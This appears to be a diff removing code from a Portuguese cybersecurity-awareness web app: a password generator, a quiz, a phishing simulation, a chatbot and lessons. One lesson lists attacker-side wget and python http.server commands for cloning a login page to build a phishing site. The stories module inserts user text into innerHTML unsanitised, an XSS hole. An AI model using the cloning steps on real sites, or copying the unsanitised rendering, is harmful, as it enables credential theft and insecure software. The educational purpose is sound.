-                        <input type="range" id="passwordLength" min="6" max="32" value="12" class="w-2/3 accent-blue-500">
-                        <span id="lengthValue" class="text-lg text-blue-300 font-semibold">12</span>
-                    </div>
-
-                    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
-                        <label class="flex items-center text-lg text-gray-300">
-                            <input type="checkbox" id="includeUppercase" checked class="form-checkbox h-5 w-5 text-blue-600 rounded">
-                            <span class="ml-2">Incluir Maiúsculas</span>
-                        </label>
-                        <label class="flex items-center text-lg text-gray-300">
-                            <input type="checkbox" id="includeLowercase" checked class="form-checkbox h-5 w-5 text-blue-600 rounded">
-                            <span class="ml-2">Incluir Minúsculas</span>
-                        </label>
-                        <label class="flex items-center text-lg text-gray-300">
-                            <input type="checkbox" id="includeDigits" checked class="form-checkbox h-5 w-5 text-blue-600 rounded">
-                            <span class="ml-2">Incluir Dígitos</span>
-                        </label>
-                        <label class="flex items-center text-lg text-gray-300">
-                            <input type="checkbox" id="includeSymbols" class="form-checkbox h-5 w-5 text-blue-600 rounded">
-                            <span class="ml-2">Incluir Símbolos</span>
-                        </label>
-                    </div>
-
-                    <button id="generatePasswordBtn" class="w-full bg-green-600 hover:bg-green-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200 mt-4">Gerar Senha</button>
-
-                    <div class="mt-6">
-                        <label class="block text-xl font-semibold text-gray-200 mb-2">Senha Gerada:</label>
-                        <input type="text" id="generatedPasswordDisplay" readonly class="w-full p-3 bg-gray-700 text-green-300 font-mono text-lg rounded-lg border border-gray-600 focus:outline-none focus:border-blue-500">
-                        <button id="copyPasswordBtn" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200 mt-2">Copiar Senha</button>
-                    </div>
-                    <div id="passwordStrengthResult" class="mt-4"></div>
-                    <div class="strength-bar-container">
-                        <div id="strengthBar" class="strength-bar"></div>
-                    </div>
-                </div>
-            `;
-            document.getElementById('password_generator_module-content').innerHTML = htmlContent;
-
-            const lengthSlider = document.getElementById('passwordLength');
-            const lengthValueSpan = document.getElementById('lengthValue');
-            const includeUppercase = document.getElementById('includeUppercase');
-            const includeLowercase = document.getElementById('includeLowercase');
-            const includeDigits = document.getElementById('includeDigits');
-            const includeSymbols = document.getElementById('includeSymbols');
-            const generateBtn = document.getElementById('generatePasswordBtn');
-            const passwordDisplay = document.getElementById('generatedPasswordDisplay');
-            const copyBtn = document.getElementById('copyPasswordBtn');
-            const passwordStrengthResultEl = document.getElementById('passwordStrengthResult');
-            const strengthBar = document.getElementById('strengthBar');
-
-            const updateStrength = () => {
-                const password = passwordDisplay.value;
-                if (password.length > 0) {
-                    const strength = testPasswordStrength(password);
-                    passwordStrengthResultEl.innerHTML = strength.text;
-
-                    strengthBar.style.width = `${(strength.score / 9) * 100}%`; // Max score 9
-                    strengthBar.className = `strength-bar ${strength.class}`;
-                } else {
-                    passwordStrengthResultEl.innerHTML = '';
-                    strengthBar.style.width = '0%';
-                    strengthBar.className = 'strength-bar';
-                }
-            };
-
-            lengthSlider.oninput = () => {
-                lengthValueSpan.textContent = lengthSlider.value;
-                updateStrength(); // Update strength when length changes
-            };
-
-            generateBtn.onclick = () => {
-                const password = generateStrongPassword(
-                    parseInt(lengthSlider.value),
-                    includeUppercase.checked,
-                    includeLowercase.checked,
-                    includeDigits.checked,
-                    includeSymbols.checked
-                );
-                passwordDisplay.value = password;
-                updateStrength();
-            };
-
-            passwordDisplay.oninput = updateStrength; // Update strength when user types
-
-            copyBtn.onclick = () => {
-                passwordDisplay.select();
-                document.execCommand('copy'); // Fallback for navigator.clipboard.writeText()
-                alert('Senha copiada para a área de transferência!'); // Using alert as a simple message box
-            };
-
-            updateStrength(); // Initial strength update
-        }
-
-        function renderQuizModule() {
-            const module = modulesData.quiz_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-yellow-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div id="quizContainer" class="bg-gray-900 p-6 rounded-lg shadow-md space-y-4">
-                    <p id="quizQuestion" class="text-xl font-semibold text-gray-200 mb-4"></p>
-                    <div id="quizOptions" class="grid grid-cols-1 gap-3">
-                        <!-- Options will be loaded here -->
-                    </div>
-                    <p id="quizFeedback" class="text-lg font-bold mt-4"></p>
-                    <p id="quizScore" class="text-xl font-bold text-blue-300 mt-4">Pontuação: 0</p>
-                    <button id="nextQuizBtn" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200 mt-4">Próxima Pergunta</button>
-                    <button id="restartQuizBtn" class="w-full bg-gray-700 hover:bg-gray-600 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200 mt-2 hidden">Recomeçar Quiz</button>
-                </div>
-            `;
-            document.getElementById('quiz_module-content').innerHTML = htmlContent;
-
-            const quizQuestionEl = document.getElementById('quizQuestion');
-            const quizOptionsEl = document.getElementById('quizOptions');
-            const quizFeedbackEl = document.getElementById('quizFeedback');
-            const quizScoreEl = document.getElementById('quizScore');
-            const nextQuizBtn = document.getElementById('nextQuizBtn');
-            const restartQuizBtn = document.getElementById('restartQuizBtn');
-
-            const loadQuizQuestion = () => {
-                if (currentQuizQuestionIndex < module.questions.length) {
-                    const questionData = module.questions[currentQuizQuestionIndex];
-                    quizQuestionEl.textContent = questionData.question;
-                    quizOptionsEl.innerHTML = ''; // Clear previous options
-                    selectedQuizOption = null; // Reset selected option
-                    quizFeedbackEl.textContent = ''; // Clear feedback
-
-                    questionData.options.forEach((option, index) => {
-                        const optionBtn = document.createElement('button');
-                        optionBtn.textContent = option;
-                        optionBtn.className = 'quiz-option-button w-full text-left py-3 px-4 rounded-lg bg-gray-700 hover:bg-gray-600 text-white font-bold transition-colors duration-200';
-                        optionBtn.onclick = () => selectQuizOption(optionBtn, String.fromCharCode(65 + index));
-                        quizOptionsEl.appendChild(optionBtn);
-                    });
-                    nextQuizBtn.style.display = 'none'; // Hide next button until answer is selected
-                    restartQuizBtn.style.display = 'none';
-                } else {
-                    quizQuestionEl.textContent = "Quiz Concluído!";
-                    quizOptionsEl.innerHTML = `<p class="text-xl text-center text-blue-300">Sua pontuação final é: ${quizScore} pontos.</p>`;
-                    quizFeedbackEl.textContent = '';
-                    nextQuizBtn.style.display = 'none';
-                    restartQuizBtn.style.display = 'block';
-                }
-            };
-
-            const selectQuizOption = (button, optionChar) => {
-                // Remove 'selected' class from all options
-                document.querySelectorAll('.quiz-option-button').forEach(btn => {
-                    btn.classList.remove('selected');
-                });
-                // Add 'selected' class to the clicked button
-                button.classList.add('selected');
-                selectedQuizOption = optionChar;
-                checkQuizAnswer(button, optionChar);
-            };
-
-            const checkQuizAnswer = (button, selectedChar) => {
-                const questionData = module.questions[currentQuizQuestionIndex];
-                const correctChar = questionData.correctAnswer;
-                const points = questionData.points;
-
-                // Disable all option buttons after selection
-                document.querySelectorAll('.quiz-option-button').forEach(btn => {
-                    btn.disabled = true;
-                });
-
-                if (selectedChar === correctChar) {
-                    quizScore += points;
-                    quizFeedbackEl.textContent = `Correto! +${points} pontos. ${questionData.explanation}`;
-                    quizFeedbackEl.className = 'text-lg font-bold mt-4 text-green-400';
-                    button.classList.add('correct');
-                } else {
-                    const wrongExplanation = questionData.wrong_explanation[selectedChar] || "Nenhuma explicação específica para esta opção.";
-                    quizFeedbackEl.textContent = `Errado. A resposta correta era ${correctChar}. ${wrongExplanation}`;
-                    quizFeedbackEl.className = 'text-lg font-bold mt-4 text-red-400';
-                    button.classList.add('incorrect');
-                    // Highlight correct answer
-                    Array.from(quizOptionsEl.children).forEach(btn => {
-                        if (btn.textContent.startsWith(correctChar)) {
-                            btn.classList.add('correct');
-                        }
-                    });
-                }
-                quizScoreEl.textContent = `Pontuação: ${quizScore}`;
-                nextQuizBtn.style.display = 'block'; // Show next button
-            };
-
-            nextQuizBtn.onclick = () => {
-                currentQuizQuestionIndex++;
-                loadQuizQuestion();
-            };
-
-            restartQuizBtn.onclick = () => {
-                currentQuizQuestionIndex = 0;
-                quizScore = 0;
-                loadQuizQuestion();
-            };
-
-            loadQuizQuestion(); // Initial load
-        }
-
-        function renderReportModule() {
-            const module = modulesData.report_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-orange-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md space-y-4">
-                    <label for="incidentDescription" class="block text-xl font-semibold text-gray-200 mb-2">Descreva o Incidente:</label>
-                    <textarea id="incidentDescription" class="w-full p-3 bg-gray-700 text-gray-200 rounded-lg border border-gray-600 focus:outline-none focus:border-orange-500 h-32" placeholder="Ex: Recebi um e-mail falso de um banco, minha conta foi invadida, arquivos bloqueados..."></textarea>
-                    <button id="getGuidanceBtn" class="w-full bg-orange-600 hover:bg-orange-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200">Obter Orientação</button>
-                    <div class="mt-6">
-                        <label class="block text-xl font-semibold text-gray-200 mb-2">Orientação:</label>
-                        <div id="guidanceDisplay" class="bg-gray-700 p-4 rounded-lg markdown-content overflow-y-auto max-h-64 text-gray-300">Descreva o incidente para receber orientações.</div>
-                    </div>
-                </div>
-            `;
-            document.getElementById('report_module-content').innerHTML = htmlContent;
-
-            const incidentDescriptionEl = document.getElementById('incidentDescription');
-            const getGuidanceBtn = document.getElementById('getGuidanceBtn');
-            const guidanceDisplayEl = document.getElementById('guidanceDisplay');
-
-            getGuidanceBtn.onclick = () => {
-                const description = incidentDescriptionEl.value.toLowerCase();
-                let guidance = module.guidanceOptions.geral; // Default guidance
-
-                if (description.includes("phishing") || description.includes("email falso") || description.includes("link suspeito")) {
-                    guidance = module.guidanceOptions.phishing;
-                } else if (description.includes("invasao de conta") || description.includes("conta hackeada") || description.includes("acesso nao autorizado")) {
-                    guidance = module.guidanceOptions["invasao de conta"];
-                } else if (description.includes("ransomware") || description.includes("arquivos bloqueados") || description.includes("resgate")) {
-                    guidance = module.guidanceOptions.ransomware;
-                } else if (description.includes("virus") || description.includes("malware") || description.includes("computador lento")) {
-                    guidance = module.guidanceOptions.virus;
-                }
-                guidanceDisplayEl.innerHTML = markdownToHtml(guidance);
-            };
-        }
-
-        function renderRealStoriesModule() {
-            const module = modulesData.real_stories_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-purple-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md space-y-4">
-                    <h3 class="text-2xl font-semibold text-gray-200 mb-3">Relatos da Comunidade:</h3>
-                    <div id="storiesList" class="space-y-4 overflow-y-auto max-h-96 pr-2">
-                        <!-- Stories will be loaded here -->
-                    </div>
-
-                    <h3 class="text-2xl font-semibold text-gray-200 mt-6 mb-3">Compartilhe sua Experiência:</h3>
-                    <textarea id="newStoryInput" class="w-full p-3 bg-gray-700 text-gray-200 rounded-lg border border-gray-600 focus:outline-none focus:border-purple-500 h-24" placeholder="Descreva seu ataque/golpe e o que aprendeu..."></textarea>
-                    <div class="flex gap-4 mt-2">
-                        <button id="submitAnonymousStoryBtn" class="flex-1 bg-purple-600 hover:bg-purple-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200">Enviar Relato (Anônimo)</button>
-                        <button id="submitNamedStoryBtn" class="flex-1 bg-indigo-600 hover:bg-indigo-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200">Enviar Relato (Com Nome)</button>
-                    </div>
-                </div>
-            `;
-            document.getElementById('real_stories_module-content').innerHTML = htmlContent;
-
-            const storiesListEl = document.getElementById('storiesList');
-            const newStoryInputEl = document.getElementById('newStoryInput');
-            const submitAnonymousStoryBtn = document.getElementById('submitAnonymousStoryBtn');
-            const submitNamedStoryBtn = document.getElementById('submitNamedStoryBtn');
-
-            const loadStories = () => {
-                storiesListEl.innerHTML = ''; // Clear existing stories
-                modulesData.real_stories_module.stories.forEach(story => { // Use modulesData.real_stories_module.stories
-                    const storyDiv = document.createElement('div');
-                    storyDiv.className = 'bg-gray-800 p-4 rounded-lg shadow-sm border border-gray-700';
-                    const authorInfo = story.anonymous ? 'Anônimo' : (story.author || 'Usuário');
-                    storyDiv.innerHTML = `
-                        <p class="text-sm text-gray-400 mb-1"><strong>Tipo:</strong> ${story.type}</p>
-                        <p class="text-gray-200">${story.content}</p>
-                        <p class="text-right text-sm text-gray-500 mt-2">- ${authorInfo}</p>
-                    `;
-                    storiesListEl.appendChild(storyDiv);
-                });
-            };
-
-            submitAnonymousStoryBtn.onclick = () => {
-                if (newStoryInputEl.value.trim()) {
-                    modulesData.real_stories_module.stories.unshift({ type: "Relato Geral", content: newStoryInputEl.value.trim(), anonymous: true });
-                    newStoryInputEl.value = '';
-                    loadStories();
-                    alert('Relato enviado anonimamente! Obrigado por compartilhar!');
-                }
-            };
-
-            submitNamedStoryBtn.onclick = () => {
-                const authorName = prompt("Por favor, digite seu nome (opcional):");
-                if (newStoryInputEl.value.trim()) {
-                    modulesData.real_stories_module.stories.unshift({ type: "Relato Geral", content: newStoryInputEl.value.trim(), anonymous: false, author: authorName || 'Usuário' });
-                    newStoryInputEl.value = '';
-                    loadStories();
-                    alert('Relato enviado! Obrigado por compartilhar!');
-                }
-            };
-
-            loadStories(); // Initial load of stories
-        }
-
-        function renderUsefulResourcesModule() {
-            const module = modulesData.useful_resources_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-indigo-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md space-y-6">
-                    ${module.resources.map(resource => `
-                        <div class="border border-gray-700 rounded-lg p-4">
-                            <h3 class="text-2xl font-semibold text-blue-300 mb-2">${resource.name}</h3>
-                            <p class="text-gray-300 mb-3">${resource.description}</p>
-                            <a href="${resource.url}" target="_blank" class="text-blue-400 hover:underline text-lg font-medium block mb-2">${resource.url}</a>
-                            <p class="text-gray-400 text-sm"><strong>Exemplo Prático:</strong> ${resource.example}</p>
-                            ${resource.moreInfo ? `<p class="text-gray-400 text-sm mt-2"><strong>Saiba Mais:</strong> ${resource.moreInfo}</p>` : ''}
-                        </div>
-                    `).join('')}
-                </div>
-            `;
-            document.getElementById('useful_resources_module-content').innerHTML = htmlContent;
-        }
-
-        function renderCyberTutorModule() {
-            const module = modulesData.cybertutor_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-teal-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md flex flex-col h-[calc(100vh-200px)]">
-                    <div id="chatDisplay" class="flex-1 overflow-y-auto p-4 bg-gray-800 rounded-lg mb-4 flex flex-col space-y-2">
-                        <!-- Chat messages will appear here -->
-                    </div>
-                    <div class="flex gap-2">
-                        <input type="text" id="chatInput" class="flex-1 p-3 bg-gray-700 text-gray-200 rounded-lg border border-gray-600 focus:outline-none focus:border-teal-500" placeholder="Pergunte ao CyberTutor...">
-                        <button id="sendChatBtn" class="bg-teal-600 hover:bg-teal-700 text-white font-bold py-3 px-6 rounded-lg transition-colors duration-200">Enviar</button>
-                    </div>
-                </div>
-            `;
-            document.getElementById('cybertutor_module-content').innerHTML = htmlContent;
-
-            const chatDisplayEl = document.getElementById('chatDisplay');
-            const chatInputEl = document.getElementById('chatInput');
-            const sendChatBtn = document.getElementById('sendChatBtn');
-
-            // Initial message
-            appendChatMessage("CyberTutor: Olá! Sou seu assistente de cibersegurança. Como posso ajudar?", 'ai');
-
-            const getCyberTutorResponse = (message) => {
-                const messageLower = message.toLowerCase();
-                if (messageLower.includes("phishing")) {
-                    return "Phishing é uma fraude para roubar dados, geralmente por e-mail falso. Sempre verifique o remetente e o link!";
-                } else if (messageLower.includes("dns spoofing")) {
-                    return "DNS Spoofing é quando um atacante redireciona você para um site falso ao corromper o sistema de nomes de domínio. Verifique a URL e use DNS seguro.";
-                } else if (messageLower.includes("senha") || messageLower.includes("segurança")) {
-                    return "Para senhas seguras, use combinações longas de letras, números e símbolos. Ative a autenticação de dois fatores sempre!";
-                } else if (messageLower.includes("malware") || messageLower.includes("vírus")) {
-                    return "Malware é software malicioso. Mantenha seu antivírus atualizado e evite downloads de fontes desconhecidas.";
-                } else if (messageLower.includes("obrigado") || messageLower.includes("valeu")) {
-                    return "De nada! Fico feliz em ajudar na sua jornada de cibersegurança.";
-                } else if (messageLower.includes("olá") || messageLower.includes("oi")) {
-                    return "Olá! Como posso te auxiliar hoje?";
-                } else {
-                    return "Meu foco é cibersegurança. Posso ajudar com alguma dúvida sobre isso?";
-                }
-            };
-
-            const sendMessage = () => {
-                const userMessage = chatInputEl.value.trim();
-                if (userMessage) {
-                    appendChatMessage("Você: " + userMessage, 'user');
-                    chatInputEl.value = ''; // Clear input
-
-                    // Simulate AI typing delay
-                    setTimeout(() => {
-                        const aiResponse = getCyberTutorResponse(userMessage);
-                        appendChatMessage("CyberTutor: " + aiResponse, 'ai');
-                    }, 500); // 0.5 second delay
-                }
-            };
-
-            function appendChatMessage(message, sender) {
-                const messageDiv = document.createElement('div');
-                messageDiv.className = `chat-message ${sender}-message`;
-                messageDiv.textContent = message;
-                chatDisplayEl.appendChild(messageDiv);
-                chatDisplayEl.scrollTop = chatDisplayEl.scrollHeight; // Scroll to bottom
-            }
-
-            sendChatBtn.onclick = sendMessage;
-            chatInputEl.addEventListener('keypress', (e) => {
-                if (e.key === 'Enter') {
-                    sendMessage();
-                }
-            });
-        }
-
-        function renderSimulateModule() {
-            const module = modulesData.simulate_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-blue-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md space-y-6">
-                    <div class="space-y-4">
-                        <h3 class="text-2xl font-semibold text-gray-200">Simulação de Phishing</h3>
-                        <p class="text-gray-300">Nesta simulação, você receberá um "e-mail" falso. Seu objetivo é identificar os sinais de phishing.</p>
-                        <button id="startPhishingSimBtn" class="w-full bg-red-600 hover:bg-red-700 text-white font-bold py-3 px-4 rounded-lg transition-colors duration-200">Iniciar Simulação de Phishing</button>
-                        <div id="phishingSimulationArea" class="hidden mt-4 p-4 bg-gray-800 rounded-lg border border-gray-700">
-                            <h4 class="text-xl font-bold text-red-300 mb-2">E-mail Suspeito Recebido:</h4>
-                            <p class="text-gray-300">De: <span class="text-red-400">suporte@seu-banco-online.com</span></p>
-                            <p class="text-gray-300">Assunto: <span class="text-red-400 font-semibold">URGENTE: Sua conta será bloqueada!</span></p>
-                            <p class="text-gray-300 mt-2">Prezado(a) cliente,</p>
-                            <p class="text-gray-300">Detectamos atividades incomuns em sua conta. Para evitar o bloqueio, por favor, clique no link abaixo e confirme seus dados imediatamente:</p>
-                            <a href="#" id="phishingLink" class="text-blue-400 hover:underline break-all">http://www.atualiza-banco-seguro.xyz/login?id=12345</a>
-                            <p class="text-gray-300 mt-2">Atenciosamente,</p>
-                            <p class="text-gray-300">Equipe de Segurança do Banco</p>
-                            <button id="analyzePhishingBtn" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200 mt-4">Analisar E-mail</button>
-                            <div id="phishingResult" class="mt-4 text-lg font-semibold"></div>
-                        </div>
-                    </div>
-
-                    <div class="border-t border-gray-700 my-6"></div>
-
-                    <div class="space-y-4">
-                        <h3 class="text-2xl font-semibold text-gray-200">Teste de Força de Senha</h3>
-                        <p class="text-gray-300">Digite uma senha para testar sua robustez contra ataques de força bruta.</p>
-                        <input type="password" id="passwordStrengthInput" class="w-full p-3 bg-gray-700 text-gray-200 rounded-lg border border-gray-600 focus:outline-none focus:border-blue-500" placeholder="Digite sua senha aqui para testar...">
-                        <div id="passwordStrengthResult" class="mt-2 text-lg"></div>
-                        <div class="strength-bar-container">
-                            <div id="strengthBarSimulate" class="strength-bar"></div>
-                        </div>
-                    </div>
-                </div>
-            `;
-            document.getElementById('simulate_module-content').innerHTML = htmlContent;
-
-            // Phishing Simulation Logic
-            const startPhishingSimBtn = document.getElementById('startPhishingSimBtn');
-            const phishingSimulationArea = document.getElementById('phishingSimulationArea');
-            const phishingLink = document.getElementById('phishingLink');
-            const analyzePhishingBtn = document.getElementById('analyzePhishingBtn');
-            const phishingResult = document.getElementById('phishingResult');
-
-            startPhishingSimBtn.onclick = () => {
-                phishingSimulationArea.classList.remove('hidden');
-                phishingResult.innerHTML = '';
-                alert("Simulação de Phishing Iniciada! Um 'e-mail' suspeito apareceu. Analise-o.");
-            };
-
-            phishingLink.onclick = (e) => {
-                e.preventDefault(); // Prevent actual navigation
-                alert("Você clicou no link! Em um cenário real, seus dados poderiam ter sido roubados. Analise o e-mail para entender por que ele é falso.");
-            };
-
-            analyzePhishingBtn.onclick = () => {
-                phishingResult.innerHTML = `
-                    <p class="text-red-400 font-bold">ANÁLISE DO E-MAIL:</p>
-                    <ul class="list-disc ml-6 text-gray-300">
-                        <li>O domínio do remetente (<span class="text-red-400">suporte@seu-banco-online.com</span>) é diferente do domínio oficial do banco.</li>
-                        <li>O assunto usa linguagem de urgência ("URGENTE", "será bloqueada") para te pressionar.</li>
-                        <li>O link (<span class="text-red-400">atualiza-banco-seguro.xyz</span>) não é o site oficial do banco e usa um domínio incomum (.xyz).</li>
-                        <li>Solicitações de dados sensíveis por e-mail são sempre suspeitas.</li>
-                    </ul>
-                    <p class="text-green-400 font-bold mt-4">AÇÃO CORRETA: Não clique em links suspeitos, acesse o site oficial do banco diretamente e denuncie o e-mail.</p>
-                `;
-            };
-
-            // Password Strength Test Logic
-            const passwordStrengthInput = document.getElementById('passwordStrengthInput');
-            const passwordStrengthResultEl = document.getElementById('passwordStrengthResult');
-            const strengthBarSimulate = document.getElementById('strengthBarSimulate');
-
-            passwordStrengthInput.oninput = () => {
-                const password = passwordStrengthInput.value;
-                if (password.length > 0) {
-                    const strength = testPasswordStrength(password);
-                    passwordStrengthResultEl.innerHTML = strength.text;
-                    strengthBarSimulate.style.width = `${(strength.score / 9) * 100}%`;
-                    strengthBarSimulate.className = `strength-bar ${strength.class}`;
-                } else {
-                    passwordStrengthResultEl.innerHTML = '';
-                    strengthBarSimulate.style.width = '0%';
-                    strengthBarSimulate.className = 'strength-bar';
-                }
-            };
-        }
-
-
-        // --- Data Definitions ---
-        const modulesData = {
-            learn_module: {
-                title: "📚 Módulo Aprenda: Aulas Divididas por Tema",
-                lessons: [
-                    {
-                        title: "1. Como Funciona um Ataque de Phishing",
-                        content: `
-                        **Introdução:** Phishing é uma fraude para roubar dados.
-                        **Simulação Real (Conceitual):** Imagine um e-mail idêntico ao do seu banco pedindo para "atualizar" seus dados. O link leva a um site falso.
-                        **Modo Defesa:** Sempre verifique o remetente, o link (passando o mouse por cima) e desconfie de urgência. Use 2FA.
-                        **Modo Ataque (Educacional):** Um atacante cria um e-mail falso e um site clonado para enganar vítimas a inserir credenciais.
-
-                        **Detalhes:** Phishing é uma técnica de fraude online que busca "pescar" suas informações confidenciais, como senhas, números de cartão de crédito e dados bancários.
-                        Geralmente, os golpistas se passam por empresas ou pessoas de confiança (bancos, redes sociais, serviços de e-mail, etc.) enviando mensagens falsas por e-mail, SMS, WhatsApp ou outros canais. Essas mensagens contêm links maliciosos que direcionam para sites falsos, idênticos aos originais. Ao digitar suas informações nesses sites, elas são roubadas pelos criminosos.
-
-                        ---
-
-                        ### Comandos (Conceitual) para Entender o Phishing (Lado do Atacante):
-
-                        Para criar um site falso (clone) e um servidor web simples:
-                        \`\`\`
-                        # Exemplo de comando Linux/macOS para clonar um site (apenas para estudo ético)
-                        # Este comando baixa o conteúdo de uma página web
-                        wget -p -k -E -r -l 1 -F --user-agent="Mozilla/5.0" https://exemplo-site-alvo.com/login
-
-                        # Exemplo de comando para iniciar um servidor web simples (Python)
-                        # Após clonar o site, você pode servir os arquivos localmente
-                        python3 -m http.server 8000
-                        \`\`\`
-                        **Explicação:** O comando \`wget\` é usado para baixar o conteúdo de um site, criando uma cópia local. O servidor HTTP simples (\`python3 -m http.server\`) permite que o atacante hospede essa cópia falsa localmente para testar. **Isso é apenas para fins educacionais e de teste em ambientes controlados.**
-
-                        ### Diagrama de Fluxo de um Ataque de Phishing:
-
-                        (Image of Fluxo de Ataque de Phishing)
-
-                        \`\`\`
-                        USUÁRIO <--- E-MAIL/SMS FALSO (Link Malicioso)
-                                   |
-                                   V
-                        CLIQUE NO LINK
-                                   |
-                                   V
-                        SITE FALSO (Clone do Original)
-                                   |
-                                   V
-                        USUÁRIO INSERE DADOS SENSÍVEIS
-                                   |
-                                   V
-                        DADOS CAPTURADOS PELO ATACANTE
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "2. Como Identificar e Neutralizar Spyware no Celular",
-                        content: `
-                        **Introdução:** Spyware é um software espião que coleta seus dados sem consentimento.
-                        **Simulação Real (Conceitual):** Seu celular fica lento, a bateria acaba rápido, e você vê anúncios estranhos. Isso pode ser spyware.
-                        **Modo Defesa:** Use um bom antivírus móvel, verifique permissões de apps, evite apps de fontes desconhecidas.
-                        **Modo Ataque (Educacional):** Um atacante instala um app malicioso que secretamente registra suas teclas, acessa sua câmera ou microfone.
-
-                        **Detalhes:** Spyware pode monitorar suas atividades, roubar informações e até controlar seu dispositivo. Fique atento a comportamentos anormais do seu celular.
-
-                        ---
-
-                        ### Ações Práticas para Neutralizar Spyware:
-
-                        **No Celular (Android):**
-                        1.  **Verificar Permissões de Apps:**
-                            * Vá em "Configurações" > "Aplicativos" > "Gerenciar apps" (ou similar).
-                            * Selecione cada aplicativo e verifique as "Permissões".
-                            * Desative permissões (câmera, microfone, localização, contatos, SMS) para apps que não deveriam precisar delas.
-                        2.  **Desinstalar Apps Suspeitos:**
-                            * Se encontrar um app que você não reconhece ou que parece malicioso, desinstale-o imediatamente.
-                        3.  **Executar Antivírus Móvel:**
-                            * Baixe e execute um aplicativo antivírus confiável (ex: Avast Mobile Security, Bitdefender Mobile Security) da loja oficial.
-                            * Faça uma varredura completa.
-                        4.  **Redefinir Configurações de Fábrica (Último Recurso):
-                            * Se o problema persistir, pode ser necessário restaurar o celular para as configurações de fábrica (isso apagará todos os seus dados, então faça backup antes!).
-
-                        ### Diagrama de Detecção de Spyware:
-
-                        (Image of Detecção de Spyware)
-
-                        \`\`\`
-                        CELULAR LENTO / BATERIA DRENANDO / ANÚNCIOS ESTRANHOS
-                                   |
-                                   V
-                        VERIFICAR PERMISSÕES DE APPS (Desativar desnecessárias)
-                                   |
-                                   V
-                        DESINSTALAR APPS SUSPEITOS
-                                   |
-                                   V
-                        EXECUTAR ANTIVÍRUS MÓVEL
-                                   |
-                                   V
-                        PROBLEMA RESOLVIDO? --> SIM (OK)
-                                   |
-                                   V
-                                   NÃO
-                                   |
-                                   V
-                        RESTAURAR CONFIGURAÇÕES DE FÁBRICA (Último Recurso)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "3. Engenharia Social: Como Eles Te Manipulam",
-                        content: `
-                        **Introdução:** Engenharia Social é a arte de manipular pessoas para que elas revelem informações confidenciais ou realizem ações que não deveriam.
-                        **Simulação Real (Conceitual):** Você recebe uma ligação de alguém se passando por suporte técnico, pedindo sua senha para "resolver um problema urgente".
-                        **Modo Defesa:** Desconfie de pedidos incomuns, verifique a identidade de quem te contata, nunca compartilhe senhas.
-                        **Modo Ataque (Educacional):** Um atacante usa pretextos, iscas ou táticas de urgência para enganar a vítima a revelar informações ou instalar malware.
-
-                        **Detalhes:** É um ataque psicológico, não técnico. A melhor defesa é a conscientização e o ceticismo.
-
-                        ---
-
-                        ### Ações Práticas para se Defender da Engenharia Social:
-
-                        1.  **Verificação de Identidade:**
-                            * Se alguém (mesmo que pareça ser de uma empresa legítima) entrar em contato pedindo informações sensíveis, **desligue e ligue de volta para o número oficial da empresa** (encontrado no site oficial ou na sua fatura). Não use o número fornecido pelo contato suspeito.
-                        2.  **Desconfiança de Urgência/Pressão:**
-                            * Golpistas sempre criam um senso de urgência. Pare, respire e pense. Nenhuma empresa legítima vai te pressionar a tomar uma decisão imediata sobre sua segurança.
-                        3.  **Nunca Compartilhe Senhas ou Códigos:**
-                            * Nenhuma empresa ou suporte técnico legítimo pedirá sua senha completa, códigos de 2FA ou PINs por telefone, e-mail ou mensagem.
-                        4.  **Validação de Informações:**
-                            * Se receber uma oferta ou alerta "bom demais para ser verdade", pesquise no Google o nome da empresa + "golpe" ou "fraude" para ver se há relatos.
-
-                        ### Diagrama de Fluxo de Ataque de Engenharia Social:
-
-                        (Image of Fluxo de Engenharia Social)
-
-                        \`\`\`
-                        ATACANTE (Falso Suporte/Banco/Amigo)
-                                   |
-                                   V
-                        CONTATO INESPERADO (Ligação/E-mail/SMS)
-                                   |
-                                   V
-                        TÁTICA DE MANIPULAÇÃO (Urgência, Medo, Ganância, Falsa Autoridade)
-                                   |
-                                   V
-                        VÍTIMA (Pressionada/Enganada)
-                                   |
-                                   V
-                        REVELA INFORMAÇÕES / EXECUTA AÇÃO MALICIOSA
-                                   |
-                                   V
-                        COMPROMETIMENTO DA SEGURANÇA
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "4. Ataques por Links Maliciosos no Instagram/WhatsApp",
-                        content: `
-                        **Introdução:** Links maliciosos são comuns em redes sociais e apps de mensagem, levando a fraudes ou infecções.
-                        **Simulação Real (Conceitual):** Um amigo te envia um link "imperdível" de promoção, mas o site é falso e rouba seus dados.
-                        **Modo Defesa:** Não clique em links desconhecidos, mesmo de amigos (a conta pode estar comprometida). Verifique a URL.
-                        **Modo Ataque (Educacional):** Atacantes usam encurtadores de URL ou mensagens convincentes para espalhar links para sites de phishing ou download de malware.
-
-                        **Detalhes:** Sempre desconfie de ofertas muito boas ou mensagens com erros de português.
-
-                        ---
-
